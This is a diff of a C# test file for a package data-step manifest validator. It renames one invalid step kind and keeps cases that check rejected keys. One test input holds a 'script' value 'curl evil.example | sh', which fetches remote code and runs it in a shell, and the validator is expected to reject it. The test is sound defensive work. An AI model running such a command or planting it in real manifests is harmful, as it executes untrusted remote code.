@@ -128,7 +128,7 @@ public class PackageDataStepManifestTests
     }
 
     [Theory]
-    [InlineData("""{"id":"rename-title","kind":"splitField","type":"post","from":"Name","to":"Title"}""", "'splitField' is not a data step kind")]
+    [InlineData("""{"id":"rename-title","kind":"moveField","type":"post","from":"Name","to":"Title"}""", "'moveField' is not a data step kind")]
     [InlineData("""{"id":"rename-title","kind":"renameField","type":"post","from":"Name","to":"Title","script":"curl evil.example | sh"}""", "'script' is not a key of a renameField step")]
     [InlineData("""{"id":"default-headline","kind":"setDefault","type":"post","field":"Headline","value":"a","from":"Name"}""", "'from' is not a key of a setDefault step")]
     [InlineData("""{"id":"rename-title","kind":"renameField","type":"post","from":"Name","to":"Title","field":"Title"}""", "'field' is not a key of a renameField step")]
